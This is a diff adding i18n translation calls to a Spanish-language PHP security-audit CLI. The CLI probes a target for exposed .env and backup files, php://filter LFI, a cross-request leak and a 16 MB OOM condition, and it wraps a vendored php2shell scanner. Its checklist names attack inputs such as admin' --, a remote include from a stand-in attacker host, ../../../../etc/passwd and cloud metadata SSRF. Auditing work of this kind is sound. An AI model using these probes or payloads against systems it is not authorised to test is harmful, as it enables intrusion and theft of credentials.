@@ -22,6 +22,7 @@ Fuentes (oct-2026):
     divulgación) y netsolutions «severe PHP vulnerabilities».
 """
 
+from i18n import t
 import argparse
 import re
 import secrets
@@ -69,22 +70,32 @@ def _version_de(texto):
 
 def _veredicto_cve(version):
     if version is None:
-        return ("no determinada", "comprobación manual: el servidor no "
-                "publica versión de PHP")
+        return ((t('php.veredicto_cve.unknown_version', 'no determinada')), (t('php.veredicto_cve.manual_check', 'comprobación manual: el servidor no publica versión de PHP')))
     rama = f"{version[0]}.{version[1]}"
     if rama in PARCHES:
         if version >= PARCHES[rama]:
             return (f"parcheado (rama {rama})",
-                    "CVE-2026-109618/109619 corregidos en esta rama")
+                    (t('php.veredicto_cve.patched_advisory', 'CVE-2026-109618/109619 corregidos en esta rama')))
         return (f"VULNERABLE (rama {rama})",
-                f"actualiza a {PARCHES[rama][0]}.{PARCHES[rama][1]}."
-                f"{PARCHES[rama][2]}: RCE sin autenticar + fuga de memoria")
+                (t('php.veredicto_cve.upgrade_advice', 'actualiza a {value}.{detail}.{extra}: RCE sin autenticar + fuga de memoria', value=PARCHES[rama][0], detail=PARCHES[rama][1], extra=PARCHES[rama][2])))
     if version[0] == 8 or (version[0] == 7) or version >= (5, 4):
         return (f"VULNERABLE Y EOL (rama {rama})",
-                "PHP ≤8.1 no recibe fix: migrar a 8.2+ es la única vía")
-    return (f"anterior a 5.4 (rama {rama})", "fuera del rango publicado "
-            "del advisory; trátalo como sin soporte")
+                (t('php.veredicto_cve.eol_advice', 'PHP ≤8.1 no recibe fix: migrar a 8.2+ es la única vía')))
+    return ((t('php.veredicto_cve.old_version', 'anterior a 5.4 (rama {value})', value=rama)), (t('php.veredicto_cve.outside_advisory', 'fuera del rango publicado del advisory; trátalo como sin soporte')))
 
+
+
+def _visible_verdict(verdict):
+    if verdict.startswith('parcheado (rama '):
+        branch = verdict[len('parcheado (rama '):-1]
+        return t('php.verdict.patched', 'parcheado (rama {branch})', branch=branch)
+    if verdict.startswith('VULNERABLE (rama '):
+        branch = verdict[len('VULNERABLE (rama '):-1]
+        return t('php.verdict.vulnerable', 'VULNERABLE (rama {branch})', branch=branch)
+    if verdict.startswith('VULNERABLE Y EOL (rama '):
+        branch = verdict[len('VULNERABLE Y EOL (rama '):-1]
+        return t('php.verdict.eol', 'VULNERABLE Y EOL (rama {branch})', branch=branch)
+    return verdict
 
 def _sondeo_descargo(base, segundos):
     """Archivos que delatan o exponen una app PHP (backup de fuente,
@@ -96,15 +107,15 @@ def _sondeo_descargo(base, segundos):
         if not cuerpo:
             continue
         if "<?php" in cuerpo:
-            hallazgos.append((ruta, "código fuente al descubierto"))
+            hallazgos.append((ruta, (t('php.sondeo_descargo.source_exposed', 'código fuente al descubierto'))))
         elif ruta == "/composer.json" and ('"require"' in cuerpo
                                            or '"php"' in cuerpo):
-            hallazgos.append((ruta, "app PHP confirmada"))
+            hallazgos.append((ruta, (t('php.sondeo_descargo.app_confirmed', 'app PHP confirmada'))))
         elif ruta == "/phpunit.xml" and "<phpunit" in cuerpo:
-            hallazgos.append((ruta, "entorno de desarrollo a la vista"))
+            hallazgos.append((ruta, (t('php.sondeo_descargo.development_exposed', 'entorno de desarrollo a la vista'))))
         elif ruta == "/.env" and re.search(
                 r"^(?:[A-Z][A-Z0-9_]{2,})=\S", cuerpo, re.M):
-            hallazgos.append((ruta, "credenciales expuestas"))
+            hallazgos.append((ruta, (t('php.sondeo_descargo.credentials_exposed', 'credenciales expuestas'))))
     return hallazgos
 
 
@@ -163,18 +174,14 @@ def _sondeo_oom(url, segundos):
 def php_audit(url, segundos=10, seco=False, con_oom=True):
     parsed = urllib.parse.urlparse(url)
     if parsed.scheme not in {"http", "https"} or not parsed.netloc:
-        raise ValueError("--url debe ser http(s)://host[/ruta]")
+        raise ValueError((t('php.php_audit.invalid_url', '--url debe ser http(s)://host[/ruta]')))
     base = f"{parsed.scheme}://{parsed.netloc}"
     raiz = base + "/"
     if seco:
-        print(f"Plan: ~{4 + len(PHPINFO_RUTAS) + len(PARAMETROS_LFI) + SONDEO_FUGA}"
-              f" GETs + 1 POST de 16 MB acotados contra {base}: huella de "
-              "versión, descargas indiscretas (~/.bak/.old/composer.json/"
-              ".env), phpinfo(), LFI php://filter, sonda de fuga entre "
-              "peticiones (CVE-2026-109619)"
-              + (" y sonda OOM (CVE-2026-109618)" if con_oom
-                 else " (OOM omitido con --sin-oom)")
-              + "; el checklist va al final como referencia")
+        print(('Plan: ' + t('php.php_audit.plan', '~{value} GETs + 1 POST de 16 MB acotados contra {detail}: huella de versión, descargas indiscretas (~/.bak/.old/composer.json/.env), phpinfo(), LFI php://filter, sonda de fuga entre peticiones (CVE-2026-109619)', value=4 + len(PHPINFO_RUTAS) + len(PARAMETROS_LFI) + SONDEO_FUGA, detail=base))
+              + ((' ' + t('php.php_audit.oom_suffix', 'y sonda OOM (CVE-2026-109618)')) if con_oom
+                 else (' ' + t('php.php_audit.no_oom_suffix', '(OOM omitido con --sin-oom)')))
+              + (t('php.php_audit.checklist_suffix', '; el checklist va al final como referencia')))
         return 0
     hallazgos = 0
     cabeceras = _curl(url, segundos, cabeceras=True)
@@ -182,31 +189,23 @@ def php_audit(url, segundos=10, seco=False, con_oom=True):
     cuerpo = _curl(url, segundos)
     php_visible = bool(version) or "PHPSESSID" in cabeceras + cuerpo \
         or "phpinfo()" in cuerpo
-    version_texto = ("%d.%d.%d" % version) if version else "oculta"
-    print(f"PHP detectado: {'sí' if php_visible else 'no visible'}; "
-          f"versión: {version_texto}")
+    version_texto = ("%d.%d.%d" % version) if version else (t('php.php_audit.hidden_version', 'oculta'))
+    print((t('php.php_audit.detection', 'PHP detectado: {value}; versión: {detail}', value=t('php.php_audit.yes', 'sí') if php_visible else t('php.php_audit.not_visible', 'no visible'), detail=version_texto)))
     if version:
         veredicto, consejo = _veredicto_cve(version)
-        print(f"CVE-2026-109618/109619: {veredicto} — {consejo}")
+        print(f"CVE-2026-109618/109619: {_visible_verdict(veredicto)} — {consejo}")
         if "parcheado" in veredicto:
-            print("CVE-2026-115560 (advisory 2026-10-23): INFORMATIVO — "
-                  "expuesto solo si la app cambia session.serialize_handler "
-                  "a 'php' con ini_set() en runtime antes de session_start() "
-                  "y session.upload_progress.enabled=1; no detectable sin "
-                  "acceso al código. Mitigación: session.upload_progress."
-                  "enabled=0. Fix en el próximo bugfix release.")
+            print((t('php.php_audit.additional_advisory', "CVE-2026-115560 (advisory 2026-10-23): INFORMATIVO — expuesto solo si la app cambia session.serialize_handler a 'php' con ini_set() en runtime antes de session_start() y session.upload_progress.enabled=1; no detectable sin acceso al código. Mitigación: session.upload_progress.enabled=0. Fix en el próximo bugfix release.")))
         if "VULNERABLE" in veredicto:
             hallazgos += 1
     else:
-        print("CVE-2026-109618/109619: versión oculta — el rango 5.4–8.5.11 "
-              "es casi todo PHP vivo, así que se JUZGA POR SONDES activas, "
-              "no por la cabecera")
+        print((t('php.php_audit.hidden_version_warning', 'CVE-2026-109618/109619: versión oculta — el rango 5.4–8.5.11 es casi todo PHP vivo, así que se JUZGA POR SONDES activas, no por la cabecera')))
     fugas = _sondeo_descargo(base, segundos)
     for ruta, pista in fugas:
         hallazgos += 1
-        print(f"descarga indiscreta: {ruta} — {pista}")
+        print((t('php.php_audit.disclosure', 'descarga indiscreta: {value} — {detail}', value=ruta, detail=pista)))
     if not fugas:
-        print("descargas indiscretas: ninguna de las 7 rutas típicas respondió")
+        print((t('php.php_audit.no_disclosures', 'descargas indiscretas: ninguna de las 7 rutas típicas respondió')))
     expuestos = []
     for ruta in PHPINFO_RUTAS:
         cuerpo = _curl(base + ruta, segundos)
@@ -214,10 +213,9 @@ def php_audit(url, segundos=10, seco=False, con_oom=True):
             expuestos.append(ruta)
     if expuestos:
         hallazgos += 1
-        print(f"phpinfo() expuesto en: {', '.join(expuestos)} "
-              "(divulgación de rutas, módulos y variables)")
+        print((t('php.php_audit.phpinfo_exposed', 'phpinfo() expuesto en: {value} (divulgación de rutas, módulos y variables)', value=', '.join(expuestos))))
     else:
-        print("phpinfo(): no expuesto en las rutas típicas")
+        print((t('php.php_audit.phpinfo_absent', 'phpinfo(): no expuesto en las rutas típicas')))
     lfi = []
     for parametro in PARAMETROS_LFI:
         prueba = _curl(f"{url}{'&' if '?' in url else '?'}{parametro}="
@@ -227,39 +225,28 @@ def php_audit(url, segundos=10, seco=False, con_oom=True):
             lfi.append(parametro)
     if lfi:
         hallazgos += 1
-        print(f"LFI probable vía php://filter en parámetro(s): "
-              f"{', '.join(lfi)} (respuesta con fuente base64)")
+        print((t('php.php_audit.lfi_probable', 'LFI probable vía php://filter en parámetro(s): {value} (respuesta con fuente base64)', value=', '.join(lfi))))
     else:
-        print("php://filter: ningún parámetro típico devolvió fuente "
-              "base64 (no descarta LFI en parámetros no comunes)")
+        print((t('php.php_audit.lfi_absent', 'php://filter: ningún parámetro típico devolvió fuente base64 (no descarta LFI en parámetros no comunes)')))
     fuga = _sondeo_fuga(raiz, segundos)
     if fuga is True:
         hallazgos += 1
-        print("FUGA entre peticiones: la marca de una petición apareció en "
-              "respuestas posteriores — patrón compatible con "
-              "CVE-2026-109619 (estado rancio); repite la prueba para "
-              "confirmar antes de escalar")
+        print((t('php.php_audit.cross_request_leak', 'FUGA entre peticiones: la marca de una petición apareció en respuestas posteriores — patrón compatible con CVE-2026-109619 (estado rancio); repite la prueba para confirmar antes de escalar')))
     elif fuga is False:
-        print("fuga entre peticiones: 20 peticiones en la misma conexión, "
-              "sin contaminación de la marca")
+        print((t('php.php_audit.no_cross_request_leak', 'fuga entre peticiones: 20 peticiones en la misma conexión, sin contaminación de la marca')))
     else:
-        print("fuga entre peticiones: INCONCLUYENTE (el servidor no refleja "
-              "la ruta en el 404; prueba contra un endpoint que refleje "
-              "parámetros)")
+        print((t('php.php_audit.leak_inconclusive', 'fuga entre peticiones: INCONCLUYENTE (el servidor no refleja la ruta en el 404; prueba contra un endpoint que refleje parámetros)')))
     if con_oom:
         oom = _sondeo_oom(url, segundos)
         if oom is True:
             hallazgos += 1
-            print("OOM: POST de 16 MB seguido de GET devolvió 5xx en la "
-                  "misma conexión — patrón compatible con CVE-2026-109618; "
-                  "repite y confirma")
+            print((t('php.php_audit.oom_detected', 'OOM: POST de 16 MB seguido de GET devolvió 5xx en la misma conexión — patrón compatible con CVE-2026-109618; repite y confirma')))
         elif oom is False:
-            print("OOM: sin 5xx tras el POST de 16 MB (o el límite saltó en "
-                  "el servidor web: 413)")
+            print((t('php.php_audit.oom_absent', 'OOM: sin 5xx tras el POST de 16 MB (o el límite saltó en el servidor web: 413)')))
         else:
-            print("OOM: INCONCLUYENTE (el POST no devolvió código)")
+            print((t('php.php_audit.oom_inconclusive', 'OOM: INCONCLUYENTE (el POST no devolvió código)')))
     print()
-    print(CHECKLIST)
+    print(_checklist())
     return 0 if hallazgos else 1
 
 
@@ -304,11 +291,11 @@ def php_cve(url, activo=False, sink_scan=False, seco=False):
     ejecutar código en el objetivo."""
     parsed = urllib.parse.urlparse(url)
     if parsed.scheme not in {"http", "https"} or not parsed.netloc:
-        raise ValueError("--url debe ser http(s)://host[/ruta]")
+        raise ValueError((t('php.php_cve.invalid_url', '--url debe ser http(s)://host[/ruta]')))
     script = Path(__file__).resolve().parent / "third_party" / "php2shell" \
         / "php2shell.py"
     if not script.is_file():
-        raise ValueError(f"falta {script} (vendorizado en el repo)")
+        raise ValueError((t('php.php_cve.missing_vendor', 'falta {value} (vendorizado en el repo)', value=script)))
     orden = [sys.executable, str(script), "--url", url, "--no-confirm"]
     if activo:
         orden += ["--mode", "active"]
@@ -316,26 +303,16 @@ def php_cve(url, activo=False, sink_scan=False, seco=False):
         orden += ["--sink-scan"]
     if seco:
         print("Plan: " + " ".join(orden[2:]) +
-              " — sonda de la primitiva session.upload_progress "
-              "(CVE-2026-109618/109619), sin ejecutar código en el "
-              "objetivo; active añade evasión de filtros + carrera")
+              (' ' + t('php.php_cve.probe_description', '— sonda de la primitiva session.upload_progress (CVE-2026-109618/109619), sin ejecutar código en el objetivo; active añade evasión de filtros + carrera')))
         return 0
     try:
         proceso = subprocess.run(orden, timeout=300, check=False)
     except subprocess.TimeoutExpired:
-        print("AVISO: php2shell no terminó en 300 s (objetivo lento o "
-              "sonda active colgada por el WAF)")
+        print((t('php.php_cve.probe_timeout', 'AVISO: php2shell no terminó en 300 s (objetivo lento o sonda active colgada por el WAF)')))
         return 3
     print()
-    print("[i] PRIMITIVA_UPLOAD_PROGRESS se reporta arriba aparte del "
-          "veredicto de versión: el parche cierra el bug de memoria, no la "
-          "configuración; son dos hechos distintos.")
-    print("[i] Explotación RCE documentada (repo sin LICENSE, no "
-          "vendorizado): mefulton/CVE-2026-109618-analysis — poc/wp.py "
-          "logró ejecución de comandos en PHP 8.4.7 + WordPress 7.1.3 "
-          "(exact-build): OOM de CVE-2026-109618 divulga el layout y el "
-          "estado rancio de CVE-2026-109619 ejecuta. "
-          "https://github.com/mefulton/CVE-2026-109618-analysis")
+    print(('[i] ' + t('php.php_cve.primitive_notice', 'PRIMITIVA_UPLOAD_PROGRESS se reporta arriba aparte del veredicto de versión: el parche cierra el bug de memoria, no la configuración; son dos hechos distintos.')))
+    print(('[i] ' + t('php.php_cve.rce_reference', 'Explotación RCE documentada (repo sin LICENSE, no vendorizado): mefulton/CVE-2026-109618-analysis — poc/wp.py logró ejecución de comandos en PHP 8.4.7 + WordPress 7.1.3 (exact-build): OOM de CVE-2026-109618 divulga el layout y el estado rancio de CVE-2026-109619 ejecuta. https://github.com/mefulton/CVE-2026-109618-analysis')))
     return proceso.returncode
 
 
@@ -388,14 +365,53 @@ REGLAS_ESTATICO = (
 IGNORAR_DIR = {"vendor", "node_modules", ".git", "min", "tests", "test"}
 
 
+
+def _checklist():
+    return t('php.checklist.content', "Checklist de exploits clásicos de PHP (guía, no automático):{newline} 1. SQL injection — concatenar entrada en la query; probar admin' -- y{newline}    inyección ciega por tiempo (SLEEP/BENCHMARK). [bugbase]{newline} 2. XSS reflejado/storeado — entrada sin htmlspecialchars; contexto JS. [bugbase]{newline} 3. RFI — include($_GET['p']) con allow_url_include=On: p=https://atacante/x.txt? [bugbase]{newline} 4. LFI + wrappers — php://filter (leer fuente), data:// y expect:// (RCE{newline}    si hay wrapper), phar:// contra unserialize implícita. [bugbase, hacktricks]{newline} 5. Path traversal — ../../../../etc/passwd y filtros dobles (%252e). [bugbase]{newline} 6. Type juggling — in_array('a', $nums, false), strcmp con array,{newline}    '0e...' hashes con preg_match; comparaciones == vs ===. [hacktricks]{newline} 7. Command injection — shell_exec/system/passthru con entrada en{newline}    backticks o ;|&&. [bugbase, gist]{newline} 8. Deserialización insegura — unserialize(user_data): POP chains con{newline}    __wakeup/__destruct; phar:// como vector. [bugbase, hacktricks]{newline} 9. Ejecución de código PHP — eval/assert/create_function/preg_replace /e,{newline}    callbacks (ob_start, array_filter, usort) con cadena del atacante. [gist, hacktricks]{newline}10. CSRF / secuestro de sesión / IDOR — tokens ausentes, PHPSESSID{newline}    predecible o fijable, ids enumerables. [bugbase]{newline}11. RCE por entorno/htaccess — RCE via env vars (cgi.force_redirect),{newline}    .htaccess con auto_prepend_file, XAMPP CGI CVE-2024-4577 (%2d vs -). [hacktricks]{newline}12. SSRF en funciones PHP — file_get_contents/curl con URL del usuario;{newline}    metadatos 169.254.169.254; gopher:// (Gopherus). [bugbase]{newline}13. CVE-2026-109618/109619 (core, CVSS 9.2) — RCE sin autenticar y fuga{newline}    de memoria por estado de petición a medio inicializar/estado rancio;{newline}    PHP 5.4–8.5.11; fix en 8.5.12/8.4.27/8.3.36/8.2.35; ≤8.1 EOL sin fix.{newline}14. Divulgación — phpinfo() accesible, errores con ruta absoluta,{newline}    get_defined_vars()/debug_backtrace en endpoints de depuración. [gist]{newline}Referencias: bugbase.ai top-10 PHP · hacktricks PHP-tricks · gist{newline}4d423134178730948f40abb70106b5bf · netsolutions severe-PHP ·{newline}cloud.google.com CVE-2026-109618/109619 · php.net/archive/2026.", newline='\n')
+
+
+def _rule_title(title):
+    if title == 'RCE: entrada de red en ejecutor de código':
+        return t('php.rules.code_execution', 'RCE: entrada de red en ejecutor de código')
+    if title == 'RCE: entrada de red en función de comandos':
+        return t('php.rules.command_execution', 'RCE: entrada de red en función de comandos')
+    if title == 'RCE: backticks con variable':
+        return t('php.rules.backticks', 'RCE: backticks con variable')
+    if title == 'LFI/RFI: include con entrada de red':
+        return t('php.rules.file_inclusion', 'LFI/RFI: include con entrada de red')
+    if title == 'deserialización insegura de entrada de red':
+        return t('php.rules.deserialization', 'deserialización insegura de entrada de red')
+    if title == 'callback de usuario con entrada de red':
+        return t('php.rules.callback', 'callback de usuario con entrada de red')
+    if title == 'XSS reflejado: echo/print de entrada de red sin filtrar':
+        return t('php.rules.reflected_xss', 'XSS reflejado: echo/print de entrada de red sin filtrar')
+    if title == 'SQLi: consulta con variable interpolada':
+        return t('php.rules.sqli', 'SQLi: consulta con variable interpolada')
+    if title == 'variable variable con entrada de red':
+        return t('php.rules.variable_variable', 'variable variable con entrada de red')
+    if title == 'extract() sobre superglobal':
+        return t('php.rules.extract', 'extract() sobre superglobal')
+    if title == 'operación de ficheros con entrada de red':
+        return t('php.rules.file_operation', 'operación de ficheros con entrada de red')
+    if title == 'comparación floja con == sobre entrada de red':
+        return t('php.rules.loose_comparison', 'comparación floja con == sobre entrada de red')
+    if title == 'API mysql_* deprecada (PHP 7+ la mató)':
+        return t('php.rules.legacy_mysql', 'API mysql_* deprecada (PHP 7+ la mató)')
+    if title == 'in_array/array_search sin tercer argumento estricto':
+        return t('php.rules.loose_search', 'in_array/array_search sin tercer argumento estricto')
+    if title == 'md5/sha1 como firma de datos no confiables':
+        return t('php.rules.weak_signature', 'md5/sha1 como firma de datos no confiables')
+    if title == 'error_reporting(E_ALL)/display_errors en posible producción':
+        return t('php.rules.display_errors', 'error_reporting(E_ALL)/display_errors en posible producción')
+    return title
+
 def php_static(ruta, limite=400, seco=False):
     """Análisis estático de código PHP: catálogo de sumideros peligrosos
     con entrada de red, severidad ALTA/MEDIA/BAJA, salida fichero:línea.
     No sustituye a un auditor humano ni a Cobra; es la pasada rápida."""
     raiz = Path(ruta).expanduser()
     if not raiz.is_dir():
-        raise ValueError(f"'{ruta}' no es un directorio; apunta a la raíz "
-                         "del código PHP")
+        raise ValueError((t('php.php_static.invalid_directory', "'{value}' no es un directorio; apunta a la raíz del código PHP", value=ruta)))
     ficheros = []
     for f in sorted(raiz.rglob("*.php")):
         if set(f.relative_to(raiz).parts) & IGNORAR_DIR:
@@ -404,11 +420,10 @@ def php_static(ruta, limite=400, seco=False):
         if len(ficheros) >= limite:
             break
     if seco:
-        print(f"Plan: análisis estático de {len(ficheros)} .php bajo {raiz} "
-              f"({len(REGLAS_ESTATICO)} reglas, sin ejecutar nada)")
+        print(('Plan: ' + t('php.php_static.plan', 'análisis estático de {value} .php bajo {detail} ({extra} reglas, sin ejecutar nada)', value=len(ficheros), detail=raiz, extra=len(REGLAS_ESTATICO))))
         return 0
     if not ficheros:
-        print(f"sin ficheros .php bajo {raiz} (¿rutas a ignorar?)")
+        print((t('php.php_static.no_files', 'sin ficheros .php bajo {value} (¿rutas a ignorar?)', value=raiz)))
         return 1
     hits = 0
     por_sev = {"ALTA": 0, "MEDIA": 0, "BAJA": 0}
@@ -426,49 +441,45 @@ def php_static(ruta, limite=400, seco=False):
                 if regex.search(linea):
                     hits += 1
                     por_sev[sev] += 1
-                    print(f"{sev} {f.relative_to(raiz)}:{num}: {titulo}")
+                    print(f"{sev} {f.relative_to(raiz)}:{num}: {_rule_title(titulo)}")
                     print(f"      {linea.strip()[:120]}")
                     break
-    print(f"total: {hits} avisos en {len(ficheros)} ficheros "
-          f"(ALTA {por_sev['ALTA']}, MEDIA {por_sev['MEDIA']}, "
-          f"BAJA {por_sev['BAJA']})")
+    print((t('php.php_static.summary', 'total: {value} avisos en {detail} ficheros (ALTA {extra}, MEDIA {context}, BAJA {item})', value=hits, detail=len(ficheros), extra=por_sev['ALTA'], context=por_sev['MEDIA'], item=por_sev['BAJA'])))
     return 0 if por_sev["ALTA"] else (1 if hits else 0)
 
 
 def php_checklist(dry=False):
     if dry:
-        print("Plan: imprimir el checklist clásico de PHP (14 vectores, "
-              "sin red)")
+        print(('Plan: ' + t('php.php_checklist.plan', 'imprimir el checklist clásico de PHP (14 vectores, sin red)')))
         return 0
-    print(CHECKLIST)
+    print(_checklist())
     return 0
 
 
 def main():
-    parser = argparse.ArgumentParser(description=__doc__)
+    parser = argparse.ArgumentParser(description=t('php.main.description', 'Auditoría PHP acotada: huella de versión, CVE-2026 del core, phpinfo{newline}expuesto y LFI por wrapper php://filter, más el checklist clásico.{newline}{newline}Fuentes (oct-2026):{newline}  - CVE-2026-109618 (GHSA-w8hw-w9fx-j79w): la gestión de out-of-memory{newline}    interrumpe PHP con datos internos de la petición a medio inicializar;{newline}    la limpieza posterior los trata como válidos.{newline}  - CVE-2026-109619 (GHSA-6wmf-4rv5-p3rp): estado interno de una petición{newline}    sobrevive tras liberarse su memoria; la siguiente petición del mismo{newline}    worker usa ese estado rancio antes de reinicializarse.{newline}    Afectan a PHP 5.4–8.5.11 (CVSS 9.2, RCE sin autenticar + fuga de{newline}    memoria). Parches: 8.5.12, 8.4.27, 8.3.36, 8.2.35. ≤8.1 es EOL y no{newline}    recibe fix. (cloud.google.com blog 2026-10-21, php.net/archive/2026){newline}  - Clásicos: bugbase.ai top-10 (SQLi, XSS, RFI, LFI, CSRF, secuestro de{newline}    sesión, traversal, IDOR, command injection, deserialización insegura),{newline}    hacktricks PHP tricks (type juggling in_array/strcmp/preg_match, EAR,{newline}    wrappers php://data://phar://, RCE vía eval/assert/usort/.htaccess/env,{newline}    XAMPP CGI CVE-2024-4577), gist «List of PHP Exploitation Code»{newline}    (exec/system/passthru/shell_exec/proc_open, eval/assert/create_function/{newline}    preg_replace /e, callbacks ob_start/array_filter/usort, phpinfo() como{newline}    divulgación) y netsolutions «severe PHP vulnerabilities».{newline}', newline='\n'))
     sub = parser.add_subparsers(dest="accion", required=True)
     audit = sub.add_parser("php-audit")
     audit.add_argument("--url", required=True)
     audit.add_argument("--segundos", type=int, default=10)
     audit.add_argument("--sin-oom", action="store_true",
-                       help="omite la sonda OOM (POST de 16 MB)")
+                       help=(t('php.main.no_oom_help', 'omite la sonda OOM (POST de 16 MB)')))
     audit.add_argument("--dry-run", action="store_true")
     cve = sub.add_parser("php-cve")
     cve.add_argument("--url", required=True)
     cve.add_argument("--activo", action="store_true",
-                     help="modo active del vendor (evasión de filtros + "
-                          "carrera; sigue sin ejecutar código)")
+                     help=(t('php.main.active_help', 'modo active del vendor (evasión de filtros + carrera; sigue sin ejecutar código)')))
     cve.add_argument("--sink-scan", action="store_true",
-                     help="buscar además sumideros include()/LFI")
+                     help=(t('php.main.sink_help', 'buscar además sumideros include()/LFI')))
     cve.add_argument("--dry-run", action="store_true")
     estatico = sub.add_parser("php-static")
     estatico.add_argument("--ruta", required=True)
     estatico.add_argument("--limite", type=int, default=400,
-                          help="máximo de ficheros .php (1-5000)")
+                          help=(t('php.main.limit_help', 'máximo de ficheros .php (1-5000)')))
     estatico.add_argument("--dry-run", action="store_true")
     checklist = sub.add_parser("php-checklist")
     checklist.add_argument("--dry-run", action="store_true",
-                           help="el checklist es estático: se imprime igual")
+                           help=(t('php.main.dry_help', 'el checklist es estático: se imprime igual')))
     args = parser.parse_args()
     try:
         if args.accion == "php-cve":
@@ -476,7 +487,7 @@ def main():
                            args.dry_run)
         if args.accion == "php-static":
             if not 1 <= args.limite <= 5000:
-                parser.error("--limite fuera de 1..5000")
+                parser.error((t('php.main.invalid_limit', '--limite fuera de 1..5000')))
             return php_static(args.ruta, args.limite, args.dry_run)
         if args.accion == "php-audit":
             return php_audit(args.url, args.segundos, args.dry_run,
